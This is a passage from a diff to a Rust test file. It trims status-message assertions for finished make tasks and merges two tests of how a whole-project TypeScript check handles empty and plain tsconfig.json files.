-    finish_pane_command(&mut app, pane, Some(0), 12_000);
-    assert_eq!(app.status, "make report finished (exit 0, 12.0 s)");
-
-    let pane = app.run_project_task(long_task("make check")).unwrap();
-    app.focus_pane(Pane::Editor);
-    app.status = String::from("Saved Makefile");
-    finish_pane_command(&mut app, pane, Some(0), 12_000);
-    assert_eq!(
-        app.status,
-        "Command in Task: make check finished: exit 0 in 12.0s"
-    );
-}
-
-/// A root tsconfig that names no files and no references compiles
-/// nothing, so the check says that rather than "no problems".
+/// Whole-project TypeScript check reports an empty `tsconfig.json` without
+/// invoking `tsc`, while plain configs (including `"files": []` paired with
+/// `include` or `extends`) still run one `tsc --noEmit`.
 #[cfg(unix)]
 #[test]
-fn a_tsconfig_that_includes_nothing_is_never_reported_clean() {
+fn tsconfig_project_check_handles_empty_and_plain_configs() {
     let tmp = fake_tsc_workspace(r#"{ "files": [] }"#);
     let (status, calls) = run_project_check(&tmp);
     assert_eq!(
@@ -1694,14 +1422,7 @@ fn a_tsconfig_that_includes_nothing_is_never_reported_clean() {
         "Whole-project check: tsconfig.json includes no files"
     );
     assert_eq!(calls, "", "nothing is run");
-}
 
-/// Negative: a plain tsconfig is still checked by one `tsc --noEmit`, and
-/// `"files": []` with an `include`, or with an `extends` base that may
-/// supply one, is a plain tsconfig.
-#[cfg(unix)]
-#[test]
-fn a_plain_tsconfig_still_gets_one_no_emit_run() {
     for tsconfig in [
         r#"{ "compilerOptions": { "strict": true } }"#,
         r#"{ "files": [], "include": ["src"] }"#,
